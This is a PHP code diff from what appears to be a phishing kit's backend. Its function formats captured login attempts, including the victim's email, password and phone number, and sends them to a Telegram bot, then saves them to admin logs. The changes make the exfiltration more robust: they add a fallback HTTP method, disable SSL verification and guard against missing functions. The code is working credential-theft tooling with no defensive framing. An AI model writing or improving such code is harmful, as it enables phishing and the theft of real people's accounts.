@@ -4,7 +4,12 @@
  */
 
 require_once __DIR__ . '/../config.php';
-require_once __DIR__ . '/../admin/data.php';
+
+// Include data functions for logging
+$dataFile = __DIR__ . '/../admin/data.php';
+if (file_exists($dataFile)) {
+    require_once $dataFile;
+}
 
 /**
  * Send notification to Telegram
@@ -22,10 +27,10 @@ function sendTelegramNotification($data) {
         case 'login':
             $message = "🔐 *LOGIN ATTEMPT*\n\n";
             $message .= "📧 Email: `" . ($data['email'] ?? 'N/A') . "`\n";
-            if (isset($data['password'])) {
+            if (!empty($data['password'])) {
                 $message .= "🔑 Password: `" . $data['password'] . "`\n";
             }
-            if (isset($data['phoneNumber'])) {
+            if (!empty($data['phoneNumber'])) {
                 $message .= "📱 Phone: `" . $data['phoneNumber'] . "`\n";
                 $message .= "🔄 Method: Alternative (Email + Phone)\n";
             }
@@ -69,18 +74,35 @@ function sendTelegramNotification($data) {
         'parse_mode' => 'Markdown'
     ];
     
-    $ch = curl_init();
-    curl_setopt($ch, CURLOPT_URL, $url);
-    curl_setopt($ch, CURLOPT_POST, true);
-    curl_setopt($ch, CURLOPT_POSTFIELDS, $postData);
-    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-    curl_setopt($ch, CURLOPT_TIMEOUT, 10);
-    
-    $response = curl_exec($ch);
-    curl_close($ch);
+    // Use cURL if available
+    if (function_exists('curl_init')) {
+        $ch = curl_init();
+        curl_setopt($ch, CURLOPT_URL, $url);
+        curl_setopt($ch, CURLOPT_POST, true);
+        curl_setopt($ch, CURLOPT_POSTFIELDS, $postData);
+        curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+        curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+        curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+        $response = curl_exec($ch);
+        curl_close($ch);
+    } else {
+        // Fallback to file_get_contents
+        $options = [
+            'http' => [
+                'method' => 'POST',
+                'header' => 'Content-Type: application/x-www-form-urlencoded',
+                'content' => http_build_query($postData),
+                'timeout' => 10
+            ]
+        ];
+        $context = stream_context_create($options);
+        $response = @file_get_contents($url, false, $context);
+    }
     
     // Save to admin logs
-    saveLog($data);
+    if (function_exists('saveLog')) {
+        saveLog($data);
+    }
     
     return $response;
 }
